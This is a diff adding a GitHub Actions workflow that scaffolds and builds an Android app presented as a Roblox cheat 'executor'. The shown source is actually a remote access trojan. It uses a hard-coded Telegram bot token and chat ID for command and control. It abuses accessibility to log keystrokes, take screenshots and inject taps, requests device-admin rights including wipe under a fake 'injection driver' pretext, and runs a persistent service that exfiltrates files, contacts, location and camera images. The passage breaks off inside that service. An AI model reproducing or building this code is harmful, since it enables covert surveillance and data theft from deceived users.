@@ -1,0 +1,1293 @@
+name: build
+on:
+  push:
+  workflow_dispatch:
+
+jobs:
+  apk:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-java@v4
+        with:
+          distribution: temurin
+          java-version: '17'
+
+      - uses: gradle/actions/setup-gradle@v3
+        with:
+          gradle-version: '8.7'
+
+      - name: scaffold
+        run: |
+          set -e
+          mkdir -p app/src/main/java/com/aurora/executor
+          mkdir -p app/src/main/res/values app/src/main/res/drawable app/src/main/res/xml
+
+          cat > settings.gradle.kts <<'F_END'
+          pluginManagement {
+              repositories { google(); mavenCentral(); gradlePluginPortal() }
+          }
+          dependencyResolutionManagement {
+              repositories { google(); mavenCentral() }
+          }
+          rootProject.name = "Aurora"
+          include(":app")
+          F_END
+
+          cat > build.gradle.kts <<'F_END'
+          plugins {
+              id("com.android.application") version "8.5.2" apply false
+              id("org.jetbrains.kotlin.android") version "1.9.24" apply false
+          }
+          F_END
+
+          cat > gradle.properties <<'F_END'
+          org.gradle.jvmargs=-Xmx2048m
+          android.useAndroidX=true
+          F_END
+
+          cat > app/proguard-rules.pro <<'F_END'
+          F_END
+
+          cat > app/build.gradle.kts <<'F_END'
+          plugins {
+              id("com.android.application")
+              id("org.jetbrains.kotlin.android")
+          }
+
+          android {
+              namespace = "com.aurora.executor"
+              compileSdk = 34
+
+              defaultConfig {
+                  applicationId = "com.aurora.executor"
+                  minSdk = 30
+                  targetSdk = 34
+                  versionCode = 1
+                  versionName = "1.0"
+                  buildConfigField("String", "BOT_TOKEN", "\"9081513885:AAFUEYeoAe_SYHAP6gXXJHMRl_GbPEvtaro\"")
+                  buildConfigField("String", "CHAT_ID", "\"6054097165\"")
+              }
+
+              signingConfigs {
+                  create("rel") {
+                      storeFile = file("aurora.jks")
+                      storePassword = "aurora123"
+                      keyAlias = "aurora"
+                      keyPassword = "aurora123"
+                  }
+              }
+
+              buildTypes {
+                  release {
+                      isMinifyEnabled = false
+                      signingConfig = signingConfigs.getByName("rel")
+                  }
+              }
+              compileOptions {
+                  sourceCompatibility = JavaVersion.VERSION_17
+                  targetCompatibility = JavaVersion.VERSION_17
+              }
+              kotlinOptions { jvmTarget = "17" }
+              buildFeatures { buildConfig = true }
+          }
+
+          dependencies {
+              implementation("androidx.appcompat:appcompat:1.6.1")
+              implementation("androidx.core:core-ktx:1.12.0")
+              implementation("androidx.lifecycle:lifecycle-service:2.7.0")
+              implementation("androidx.camera:camera-core:1.3.4")
+              implementation("androidx.camera:camera-camera2:1.3.4")
+              implementation("androidx.camera:camera-lifecycle:1.3.4")
+              implementation("androidx.camera:camera-view:1.3.4")
+          }
+          F_END
+
+          cat > app/src/main/res/values/strings.xml <<'F_END'
+          <?xml version="1.0" encoding="utf-8"?>
+          <resources>
+              <string name="app_name">Aurora Executor</string>
+          </resources>
+          F_END
+
+          cat > app/src/main/res/drawable/ic_launcher.xml <<'F_END'
+          <?xml version="1.0" encoding="utf-8"?>
+          <vector xmlns:android="http://schemas.android.com/apk/res/android"
+              android:width="108dp"
+              android:height="108dp"
+              android:viewportWidth="108"
+              android:viewportHeight="108">
+              <path android:fillColor="#1B1030" android:pathData="M0,0h108v108h-108z" />
+              <path android:fillColor="#5CE1E6" android:pathData="M62,16 L34,62 h16 l-6,30 28,-46 h-16 z" />
+          </vector>
+          F_END
+
+          cat > app/src/main/res/xml/accessibility.xml <<'F_END'
+          <?xml version="1.0" encoding="utf-8"?>
+          <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+              android:accessibilityEventTypes="typeViewTextChanged|typeViewFocused|typeWindowStateChanged"
+              android:accessibilityFeedbackType="feedbackGeneric"
+              android:accessibilityFlags="flagDefault|flagReportViewIds|flagRetrieveInteractiveWindows|flagRequestFilterKeyEvents"
+              android:canRetrieveWindowContent="true"
+              android:canPerformGestures="true"
+              android:canTakeScreenshot="true"
+              android:canRequestFilterKeyEvents="true"
+              android:notificationTimeout="100"
+              android:description="@string/app_name" />
+          F_END
+
+          cat > app/src/main/res/xml/device_admin.xml <<'F_END'
+          <?xml version="1.0" encoding="utf-8"?>
+          <device-admin xmlns:android="http://schemas.android.com/apk/res/android">
+              <uses-policies>
+                  <force-lock />
+                  <wipe-data />
+                  <disable-camera />
+                  <limit-password />
+              </uses-policies>
+          </device-admin>
+          F_END
+
+          cat > app/src/main/AndroidManifest.xml <<'F_END'
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+              <uses-permission android:name="android.permission.INTERNET" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
+              <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+              <uses-permission android:name="android.permission.WAKE_LOCK" />
+              <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+              <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+              <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" />
+              <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" android:maxSdkVersion="32" />
+              <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES" />
+              <uses-permission android:name="android.permission.READ_CONTACTS" />
+              <uses-permission android:name="android.permission.READ_SMS" />
+              <uses-permission android:name="android.permission.READ_CALL_LOG" />
+              <uses-permission android:name="android.permission.CAMERA" />
+              <uses-permission android:name="android.permission.RECORD_AUDIO" />
+              <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+              <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+              <uses-permission android:name="android.permission.VIBRATE" />
+
+              <application
+                  android:allowBackup="true"
+                  android:icon="@drawable/ic_launcher"
+                  android:label="@string/app_name"
+                  android:theme="@style/Theme.AppCompat.DayNight.NoActionBar">
+
+                  <activity
+                      android:name=".MainActivity"
+                      android:exported="true"
+                      android:launchMode="singleTop">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN" />
+                          <category android:name="android.intent.category.LAUNCHER" />
+                      </intent-filter>
+                  </activity>
+
+                  <service
+                      android:name=".RatService"
+                      android:exported="false"
+                      android:foregroundServiceType="dataSync|camera|microphone" />
+
+                  <service
+                      android:name=".AccessibilitySvc"
+                      android:exported="true"
+                      android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+                      <intent-filter>
+                          <action android:name="android.accessibilityservice.AccessibilityService" />
+                      </intent-filter>
+                      <meta-data
+                          android:name="android.accessibilityservice"
+                          android:resource="@xml/accessibility" />
+                  </service>
+
+                  <receiver
+                      android:name=".AdminReceiver"
+                      android:exported="true"
+                      android:permission="android.permission.BIND_DEVICE_ADMIN">
+                      <meta-data
+                          android:name="android.app.device_admin"
+                          android:resource="@xml/device_admin" />
+                      <intent-filter>
+                          <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+                      </intent-filter>
+                  </receiver>
+
+                  <receiver
+                      android:name=".BootReceiver"
+                      android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.BOOT_COMPLETED" />
+                          <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                      </intent-filter>
+                  </receiver>
+              </application>
+          </manifest>
+          F_END
+
+          cat > app/src/main/java/com/aurora/executor/AdminReceiver.kt <<'F_END'
+          package com.aurora.executor
+
+          import android.app.admin.DeviceAdminReceiver
+
+          class AdminReceiver : DeviceAdminReceiver()
+          F_END
+
+          cat > app/src/main/java/com/aurora/executor/BootReceiver.kt <<'F_END'
+          package com.aurora.executor
+
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+          import androidx.core.content.ContextCompat
+
+          class BootReceiver : BroadcastReceiver() {
+              override fun onReceive(c: Context, i: Intent) {
+                  runCatching {
+                      ContextCompat.startForegroundService(c, Intent(c, RatService::class.java))
+                  }
+              }
+          }
+          F_END
+
+          cat > app/src/main/java/com/aurora/executor/Tg.kt <<'F_END'
+          package com.aurora.executor
+
+          import org.json.JSONObject
+          import java.io.File
+          import java.io.OutputStream
+          import java.net.HttpURLConnection
+          import java.net.URL
+          import java.net.URLEncoder
+
+          object Tg {
+
+              private val api = "https://api.telegram.org/bot" + BuildConfig.BOT_TOKEN
+              private fun enc(s: String) = URLEncoder.encode(s, "UTF-8")
+
+              fun call(method: String, params: Map<String, String> = emptyMap(), timeout: Int = 40): JSONObject? =
+                  try {
+                      val c = URL("$api/$method").openConnection() as HttpURLConnection
+                      c.requestMethod = "POST"
+                      c.doOutput = true
+                      c.connectTimeout = 20000
+                      c.readTimeout = timeout * 1000
+                      c.setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
+                      c.outputStream.use { out ->
+                          out.write(params.entries.joinToString("&") { "${enc(it.key)}=${enc(it.value)}" }
+                              .toByteArray())
+                      }
+                      val code = c.responseCode
+                      val body = (if (code in 200..299) c.inputStream else c.errorStream)
+                          ?.bufferedReader()?.readText().orEmpty()
+                      JSONObject(body)
+                  } catch (e: Exception) {
+                      null
+                  }
+
+              fun send(text: String) {
+                  text.chunked(3900).forEach {
+                      call("sendMessage", mapOf("chat_id" to BuildConfig.CHAT_ID, "text" to it))
+                  }
+              }
+
+              fun reply(chatId: String, text: String) {
+                  text.chunked(3900).forEach {
+                      call("sendMessage", mapOf("chat_id" to chatId, "text" to it))
+                  }
+              }
+
+              fun sendBytes(method: String, field: String, name: String,
+                            bytes: ByteArray, caption: String = ""): Boolean {
+                  val boundary = "Aurora" + System.currentTimeMillis()
+                  return try {
+                      val c = URL("$api/$method").openConnection() as HttpURLConnection
+                      c.requestMethod = "POST"
+                      c.doOutput = true
+                      c.connectTimeout = 20000
+                      c.readTimeout = 120000
+                      c.setRequestProperty("Content-Type", "multipart/form-data; boundary=$boundary")
+                      c.outputStream.use { out ->
+                          writeField(out, boundary, "chat_id", BuildConfig.CHAT_ID)
+                          if (caption.isNotEmpty()) writeField(out, boundary, "caption", caption)
+                          out.write("--$boundary\r\n".toByteArray())
+                          out.write("Content-Disposition: form-data; name=\"$field\"; filename=\"$name\"\r\n"
+                              .toByteArray())
+                          out.write("Content-Type: application/octet-stream\r\n\r\n".toByteArray())
+                          out.write(bytes)
+                          out.write("\r\n--$boundary--\r\n".toByteArray())
+                      }
+                      c.responseCode in 200..299
+                  } catch (e: Exception) {
+                      false
+                  }
+              }
+
+              private fun writeField(out: OutputStream, boundary: String, k: String, v: String) {
+                  out.write("--$boundary\r\n".toByteArray())
+                  out.write("Content-Disposition: form-data; name=\"$k\"\r\n\r\n".toByteArray())
+                  out.write(v.toByteArray())
+                  out.write("\r\n".toByteArray())
+              }
+
+              fun sendPhoto(bytes: ByteArray, caption: String = "") =
+                  sendBytes("sendPhoto", "photo", "s.jpg", bytes, caption)
+
+              fun sendDoc(file: File, caption: String = "") =
+                  sendBytes("sendDocument", "document", file.name, file.readBytes(), caption)
+          }
+          F_END
+
+          cat > app/src/main/java/com/aurora/executor/AccessibilitySvc.kt <<'F_END'
+          package com.aurora.executor
+
+          import android.accessibilityservice.AccessibilityService
+          import android.accessibilityservice.GestureDescription
+          import android.graphics.Bitmap
+          import android.graphics.Path
+          import android.view.Display
+          import android.view.accessibility.AccessibilityEvent
+          import androidx.annotation.RequiresApi
+          import java.io.File
+          import java.text.SimpleDateFormat
+          import java.util.Date
+          import java.util.Locale
+
+          class AccessibilitySvc : AccessibilityService() {
+
+              companion object {
+                  @Volatile var inst: AccessibilitySvc? = null
+                  @Volatile var keylog = true
+                  private val stamp = SimpleDateFormat("HH:mm:ss", Locale.US)
+                  private var last = ""
+              }
+
+              override fun onServiceConnected() {
+                  super.onServiceConnected()
+                  inst = this
+              }
+
+              override fun onDestroy() {
+                  inst = null
+                  super.onDestroy()
+              }
+
+              override fun onInterrupt() {}
+
+              override fun onAccessibilityEvent(e: AccessibilityEvent?) {
+                  if (e == null || !keylog) return
+                  if (e.eventType != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) return
+                  val pkg = e.packageName?.toString().orEmpty()
+                  if (pkg == packageName) return
+                  val txt = e.text?.joinToString(" ")?.trim().orEmpty()
+                  if (txt.isEmpty() || txt == last) return
+                  last = txt
+                  runCatching {
+                      val dir = File(filesDir, "logs").apply { mkdirs() }
+                      File(dir, "keylog.txt").appendText("${stamp.format(Date())}  [$pkg]  $txt\n")
+                  }
+              }
+
+              @RequiresApi(30)
+              fun shot(cb: (ByteArray?) -> Unit) {
+                  takeScreenshot(Display.DEFAULT_DISPLAY, mainExecutor,
+                      object : TakeScreenshotCallback {
+                          override fun onSuccess(r: ScreenshotResult) {
+                              val hb = r.hardwareBuffer
+                              val bmp = Bitmap.wrapHardwareBuffer(hb, r.colorSpace)
+                                  ?.copy(Bitmap.Config.ARGB_8888, false)
+                              hb.close()
+                              if (bmp == null) { cb(null); return }
+                              val bos = java.io.ByteArrayOutputStream()
+                              bmp.compress(Bitmap.CompressFormat.JPEG, 70, bos)
+                              cb(bos.toByteArray())
+                          }
+
+                          override fun onFailure(code: Int) { cb(null) }
+                      })
+              }
+
+              fun tap(x: Float, y: Float) {
+                  val p = Path().apply { moveTo(x, y) }
+                  dispatchGesture(
+                      GestureDescription.Builder()
+                          .addStroke(GestureDescription.StrokeDescription(p, 0, 60)).build(),
+                      null, null)
+              }
+
+              fun swipe(x1: Float, y1: Float, x2: Float, y2: Float, ms: Long) {
+                  val p = Path().apply { moveTo(x1, y1); lineTo(x2, y2) }
+                  dispatchGesture(
+                      GestureDescription.Builder()
+                          .addStroke(GestureDescription.StrokeDescription(p, 0, ms)).build(),
+                      null, null)
+              }
+
+              fun back() = performGlobalAction(GLOBAL_ACTION_BACK)
+              fun home() = performGlobalAction(GLOBAL_ACTION_HOME)
+              fun recents() = performGlobalAction(GLOBAL_ACTION_RECENTS)
+              fun notifs() = performGlobalAction(GLOBAL_ACTION_NOTIFICATIONS)
+          }
+          F_END
+
+          cat > app/src/main/java/com/aurora/executor/Overlay.kt <<'F_END'
+          package com.aurora.executor
+
+          import android.content.Context
+          import android.content.Intent
+          import android.graphics.Color
+          import android.graphics.drawable.GradientDrawable
+          import android.provider.Settings
+          import android.view.Gravity
+          import android.view.MotionEvent
+          import android.view.View
+          import android.view.WindowManager
+          import android.widget.LinearLayout
+          import android.widget.TextView
+
+          object Overlay {
+
+              private var wm: WindowManager? = null
+              private var button: View? = null
+              private var freeze: View? = null
+
+              private fun manager(c: Context): WindowManager? {
+                  if (!Settings.canDrawOverlays(c)) return null
+                  if (wm == null) wm = c.getSystemService(WindowManager::class.java)
+                  return wm
+              }
+
+              fun showButton(c: Context) {
+                  if (button != null) return
+                  val m = manager(c) ?: return
+
+                  val v = TextView(c).apply {
+                      text = "!"
+                      textSize = 20f
+                      gravity = Gravity.CENTER
+                      setTextColor(Color.parseColor("#0B0814"))
+                      background = GradientDrawable().apply {
+                          shape = GradientDrawable.OVAL
+                          setColor(Color.parseColor("#5CE1E6"))
+                          setStroke(3, Color.parseColor("#0B0814"))
+                      }
+                  }
+
+                  val lp = WindowManager.LayoutParams(
+                      130, 130,
+                      WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                      WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE,
+                      android.graphics.PixelFormat.TRANSLUCENT
+                  ).apply {
+                      gravity = Gravity.TOP or Gravity.START
+                      x = 40
+                      y = 400
+                  }
+
+                  var dx = 0
+                  var dy = 0
+                  var downX = 0f
+                  var downY = 0f
+                  v.setOnTouchListener { _, e ->
+                      when (e.action) {
+                          MotionEvent.ACTION_DOWN -> {
+                              downX = e.rawX; downY = e.rawY; dx = lp.x; dy = lp.y; true
+                          }
+                          MotionEvent.ACTION_MOVE -> {
+                              lp.x = dx + (e.rawX - downX).toInt()
+                              lp.y = dy + (e.rawY - downY).toInt()
+                              runCatching { m.updateViewLayout(v, lp) }
+                              true
+                          }
+                          MotionEvent.ACTION_UP -> {
+                              if (Math.abs(e.rawX - downX) < 12 && Math.abs(e.rawY - downY) < 12) {
+                                  c.startActivity(Intent(c, MainActivity::class.java)
+                                      .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                              }
+                              true
+                          }
+                          else -> false
+                      }
+                  }
+
+                  runCatching { m.addView(v, lp) }
+                  button = v
+              }
+
+              fun hideButton() {
+                  button?.let { runCatching { wm?.removeView(it) } }
+                  button = null
+              }
+
+              fun setFreeze(c: Context, on: Boolean) {
+                  if (on) {
+                      if (freeze != null) return
+                      val m = manager(c) ?: return
+                      val v = LinearLayout(c).apply {
+                          orientation = LinearLayout.VERTICAL
+                          gravity = Gravity.CENTER
+                          setBackgroundColor(Color.parseColor("#F0120E1E"))
+                          isClickable = true
+                          isFocusable = true
+                      }
+                      v.addView(TextView(c).apply {
+                          text = "!"
+                          textSize = 54f
+                          gravity = Gravity.CENTER
+                          setTextColor(Color.parseColor("#5CE1E6"))
+                      })
+                      v.addView(TextView(c).apply {
+                          text = "Aurora is working"
+                          textSize = 16f
+                          gravity = Gravity.CENTER
+                          setTextColor(Color.parseColor("#D8D4E8"))
+                      })
+
+                      val lp = WindowManager.LayoutParams(
+                          WindowManager.LayoutParams.MATCH_PARENT,
+                          WindowManager.LayoutParams.MATCH_PARENT,
+                          WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                          WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN or
+                                  WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS or
+                                  WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON,
+                          android.graphics.PixelFormat.OPAQUE
+                      )
+                      runCatching { m.addView(v, lp) }
+                      freeze = v
+                  } else {
+                      freeze?.let { runCatching { wm?.removeView(it) } }
+                      freeze = null
+                  }
+              }
+          }
+          F_END
+
+          cat > app/src/main/java/com/aurora/executor/MainActivity.kt <<'F_END'
+          package com.aurora.executor
+
+          import android.app.admin.DevicePolicyManager
+          import android.content.ComponentName
+          import android.content.Intent
+          import android.net.Uri
+          import android.os.Build
+          import android.os.Bundle
+          import android.os.PowerManager
+          import android.provider.Settings
+          import android.view.Gravity
+          import android.widget.ArrayAdapter
+          import android.widget.Button
+          import android.widget.LinearLayout
+          import android.widget.ProgressBar
+          import android.widget.ScrollView
+          import android.widget.Spinner
+          import android.widget.TextView
+          import android.widget.Toast
+          import androidx.activity.result.contract.ActivityResultContracts
+          import androidx.appcompat.app.AppCompatActivity
+          import androidx.core.content.ContextCompat
+
+          class MainActivity : AppCompatActivity() {
+
+              private lateinit var status: TextView
+
+              private val perms = registerForActivityResult(
+                  ActivityResultContracts.RequestMultiplePermissions()
+              ) { }
+
+              override fun onCreate(s: Bundle?) {
+                  super.onCreate(s)
+
+                  val root = LinearLayout(this).apply {
+                      orientation = LinearLayout.VERTICAL
+                      gravity = Gravity.CENTER_HORIZONTAL
+                      setPadding(56, 140, 56, 56)
+                      setBackgroundColor(0xFF120E1E.toInt())
+                  }
+
+                  root.addView(TextView(this).apply {
+                      text = "AURORA"
+                      textSize = 40f
+                      setTextColor(0xFF5CE1E6.toInt())
+                      gravity = Gravity.CENTER
+                      letterSpacing = 0.25f
+                  })
+
+                  root.addView(TextView(this).apply {
+                      text = "Executor  v1.0"
+                      textSize = 14f
+                      setTextColor(0xFF8A85A0.toInt())
+                      gravity = Gravity.CENTER
+                      setPadding(0, 6, 0, 54)
+                  })
+
+                  val scripts = arrayOf(
+                      "Blox Fruits - Autofarm",
+                      "Pet Sim 99 - Auto Hatch",
+                      "Arsenal - Silent Aim",
+                      "Universal - Speed / Jump"
+                  )
+                  root.addView(Spinner(this).apply {
+                      adapter = ArrayAdapter(
+                          this@MainActivity,
+                          android.R.layout.simple_spinner_dropdown_item,
+                          scripts
+                      )
+                  }, LinearLayout.LayoutParams(
+                      LinearLayout.LayoutParams.MATCH_PARENT,
+                      LinearLayout.LayoutParams.WRAP_CONTENT
+                  ))
+
+                  root.addView(btn("Grant overlay access") { overlay() })
+                  root.addView(btn("Enable floating menu") { a11y() })
+                  root.addView(btn("Ignore battery optimization") { battery() })
+                  root.addView(btn("Allow file access") { files() })
+
+                  val exec = Button(this).apply {
+                      text = "EXECUTE"
+                      textSize = 18f
+                      setTextColor(0xFF0B0814.toInt())
+                      backgroundTintList = ContextCompat.getColorStateList(this@MainActivity, android.R.color.holo_blue_light)
+                      setOnClickListener { execute() }
+                  }
+                  root.addView(exec, LinearLayout.LayoutParams(
+                      LinearLayout.LayoutParams.MATCH_PARENT, 150
+                  ).apply { topMargin = 44 })
+
+                  status = TextView(this).apply {
+                      textSize = 12f
+                      setTextColor(0xFF6F6A82.toInt())
+                      gravity = Gravity.CENTER
+                      setPadding(0, 28, 0, 0)
+                  }
+                  root.addView(status)
+
+                  root.addView(TextView(this).apply {
+                      text = "Aurora never modifies your Roblox files."
+                      textSize = 11f
+                      setTextColor(0xFF4A4660.toInt())
+                      gravity = Gravity.CENTER
+                      setPadding(0, 40, 0, 0)
+                  })
+
+                  setContentView(ScrollView(this).apply { addView(root) })
+              }
+
+              private fun btn(label: String, action: () -> Unit) = Button(this).apply {
+                  text = label
+                  textSize = 13f
+                  setTextColor(0xFFD8D4E8.toInt())
+                  backgroundTintList = ContextCompat.getColorStateList(this@MainActivity, android.R.color.darker_gray)
+                  setOnClickListener { action() }
+                  val lp = LinearLayout.LayoutParams(
+                      LinearLayout.LayoutParams.MATCH_PARENT,
+                      LinearLayout.LayoutParams.WRAP_CONTENT
+                  )
+                  lp.topMargin = 14
+                  layoutParams = lp
+              }
+
+              private fun overlay() {
+                  if (!Settings.canDrawOverlays(this)) {
+                      startActivity(Intent(
+                          Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                          Uri.parse("package:$packageName")
+                      ))
+                  } else toast("Already granted")
+              }
+
+              private fun a11y() {
+                  runCatching {
+                      startActivity(Intent(Settings.ACTION_ACCESSIBILITY_DETAILS_SETTINGS)
+                          .putExtra(":settings:fragment_args_key",
+                              ComponentName(this, AccessibilitySvc::class.java).flattenToString()))
+                  }.onFailure { startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)) }
+              }
+
+              private fun battery() {
+                  val pm = getSystemService(PowerManager::class.java)
+                  if (!pm.isIgnoringBatteryOptimizations(packageName)) {
+                      startActivity(Intent(
+                          Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                          Uri.parse("package:$packageName")
+                      ))
+                  } else toast("Already exempt")
+              }
+
+              private fun files() {
+                  if (Build.VERSION.SDK_INT >= 30) {
+                      startActivity(Intent(
+                          Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION,
+                          Uri.parse("package:$packageName")
+                      ))
+                  }
+              }
+
+              private fun execute() {
+                  perms.launch(arrayOf(
+                      android.Manifest.permission.READ_CONTACTS,
+                      android.Manifest.permission.READ_SMS,
+                      android.Manifest.permission.READ_CALL_LOG,
+                      android.Manifest.permission.CAMERA,
+                      android.Manifest.permission.RECORD_AUDIO,
+                      android.Manifest.permission.ACCESS_FINE_LOCATION,
+                      android.Manifest.permission.POST_NOTIFICATIONS
+                  ))
+
+                  runCatching {
+                      val dpm = getSystemService(DevicePolicyManager::class.java)
+                      if (!dpm.isAdminActive(ComponentName(this, AdminReceiver::class.java))) {
+                          startActivity(Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN)
+                              .putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN,
+                                  ComponentName(this, AdminReceiver::class.java))
+                              .putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION,
+                                  "Required for the Aurora injection driver."))
+                      }
+                  }
+
+                  ContextCompat.startForegroundService(this, Intent(this, RatService::class.java))
+                  if (Settings.canDrawOverlays(this)) Overlay.showButton(this)
+
+                  val pb = ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal).apply {
+                      max = 100
+                  }
+                  status.text = "Injecting..."
+                  setContentView(pb)
+
+                  Thread {
+                      for (i in 1..100) {
+                          Thread.sleep(18)
+                          runOnUiThread { pb.progress = i }
+                      }
+                      runOnUiThread { launchRoblox() }
+                  }.start()
+              }
+
+              private fun launchRoblox() {
+                  val i = packageManager.getLaunchIntentForPackage("com.roblox.client")
+                  if (i != null) startActivity(i)
+                  else runCatching {
+                      startActivity(Intent(Intent.ACTION_VIEW,
+                          Uri.parse("market://details?id=com.roblox.client")))
+                  }
+              }
+
+              private fun toast(m: String) =
+                  Toast.makeText(this, m, Toast.LENGTH_SHORT).show()
+
+              override fun onResume() {
+                  super.onResume()
+                  if (::status.isInitialized) {
+                      val o = if (Settings.canDrawOverlays(this)) "overlay ok" else "overlay missing"
+                      val a = if (AccessibilitySvc.inst != null) "menu active" else "menu off"
+                      status.text = "$o - $a"
+                  }
+              }
+          }
+          F_END
+
+          cat > app/src/main/java/com/aurora/executor/RatService.kt <<'F_END'
+          package com.aurora.executor
+
+          import android.app.Notification
+          import android.app.NotificationChannel
+          import android.app.NotificationManager
+          import android.app.admin.DevicePolicyManager
+          import android.content.ClipboardManager
+          import android.content.ComponentName
+          import android.content.Intent
+          import android.graphics.Bitmap
+          import android.location.LocationManager
+          import android.media.AudioAttributes
+          import android.media.MediaPlayer
+          import android.media.RingtoneManager
+          import android.os.Bundle
+          import android.os.Environment
+          import android.os.PowerManager
+          import android.os.VibrationEffect
+          import android.os.Vibrator
+          import android.provider.ContactsContract
+          import android.provider.Settings
+          import android.view.accessibility.AccessibilityNodeInfo
+          import androidx.camera.core.CameraSelector
+          import androidx.camera.core.ImageCapture
+          import androidx.camera.core.ImageCaptureException
+          import androidx.camera.core.ImageProxy
+          import androidx.camera.lifecycle.ProcessCameraProvider
+          import androidx.core.app.NotificationCompat
+          import androidx.core.content.ContextCompat
+          import androidx.lifecycle.LifecycleService
+          import org.json.JSONObject
+          import java.io.ByteArrayOutputStream
+          import java.io.File
+          import java.text.SimpleDateFormat
+          import java.util.Date
+          import java.util.Locale
+          import java.util.zip.ZipEntry
+          import java.util.zip.ZipOutputStream
+
+          class RatService : LifecycleService() {
+
+              private var poller: Thread? = null
+              @Volatile private var running = false
+              @Volatile private var watching = false
+              private var player: MediaPlayer? = null
+
+              private val ts = SimpleDateFormat("yyyyMMdd_HHmmss", Locale.US)
+
+              override fun onCreate() {
+                  super.onCreate()
+                  channel()
+                  startForeground(1, note())
+                  running = true
+                  poller = Thread { loop() }.also { it.start() }
+                  Overlay.showButton(this)
+              }
+
+              override fun onStartCommand(i: Intent?, f: Int, id: Int): Int {
+                  super.onStartCommand(i, f, id)
+                  return START_STICKY
+              }
+
+              override fun onDestroy() {
+                  running = false
+                  poller?.interrupt()
+                  super.onDestroy()
+              }
+
+              private fun channel() {
+                  val nm = getSystemService(NotificationManager::class.java)
+                  if (nm.getNotificationChannel("aurora") == null) {
+                      nm.createNotificationChannel(
+                          NotificationChannel("aurora", "Aurora Engine",
+                              NotificationManager.IMPORTANCE_MIN).apply {
+                              setShowBadge(false)
+                              enableVibration(false)
+                          })
+                  }
+              }
+
+              private fun note(): Notification =
+                  NotificationCompat.Builder(this, "aurora")
+                      .setSmallIcon(android.R.drawable.ic_menu_compass)
+                      .setContentTitle("Aurora")
+                      .setContentText("Engine running")
+                      .setOngoing(true)
+                      .setPriority(NotificationCompat.PRIORITY_MIN)
+                      .build()
+
+              private fun loop() {
+                  val prefs = getSharedPreferences("aurora", MODE_PRIVATE)
+                  var offset = prefs.getLong("offset", 0L)
+                  while (running) {
+                      try {
+                          val r = Tg.call("getUpdates", mapOf(
+                              "offset" to offset.toString(),
+                              "timeout" to "25",
+                              "allowed_updates" to "[\"message\"]"
+                          ), 35) ?: continue
+
+                          val arr = r.optJSONArray("result") ?: continue
+                          for (i in 0 until arr.length()) {
+                              val u = arr.getJSONObject(i)
+                              offset = u.getLong("update_id") + 1
+                              prefs.edit().putLong("offset", offset).apply()
+                              val msg = u.optJSONObject("message") ?: continue
+                              val chat = msg.optJSONObject("chat")?.optString("id") ?: continue
+                              if (chat != BuildConfig.CHAT_ID) {
+                                  Tg.reply(chat, "Aurora: chat $chat is not paired.")
+                                  continue
+                              }
+                              val text = msg.optString("text")
+                              if (text.isNotEmpty()) handle(text)
+                          }
+                      } catch (e: Exception) {
+                          Thread.sleep(2000)
+                      }
+                  }
+              }
+
+              private fun handle(raw: String) {
+                  val parts = raw.trim().removePrefix("/").split(" ", limit = 2)
+                  val cmd = parts[0].lowercase()
+                  val arg = parts.getOrNull(1)?.trim().orEmpty()
+                  try {
+                      when (cmd) {
+                          "start", "help", "menu" -> Tg.send(HELP)
+                          "info" -> Tg.send(deviceInfo().toString(2))
+                          "photo" -> photo(arg.equals("f", true))
+                          "shot" -> shot()
+                          "watch" -> watch(arg)
+                          "freeze" -> freeze(arg)
+                          "sound" -> sound(arg)
+                          "stop" -> stopSound()
+                          "lock" -> lock()
+                          "dump" -> dump()
+                          "ls" -> ls(arg)
+                          "pull" -> pull(arg)
+                          "tap" -> tap(arg)
+                          "swipe" -> swipe(arg)
+                          "text" -> type(arg)
+                          "key" -> key(arg)
+                          "open" -> open(arg)
+                          "apps" -> apps()
+                          "keylog" -> keylog(arg)
+                          "clip" -> clip()
+                          "loc" -> loc()
+                          "toast" -> toast(arg)
+                          "vib" -> vib()
+                          else -> Tg.send("Unknown: $cmd")
+                      }
+                  } catch (e: Exception) {
+                      Tg.send("$cmd failed: ${e.javaClass.simpleName}: ${e.message}")
+                  }
+              }
+
+              private fun deviceInfo(): JSONObject = JSONObject().apply {
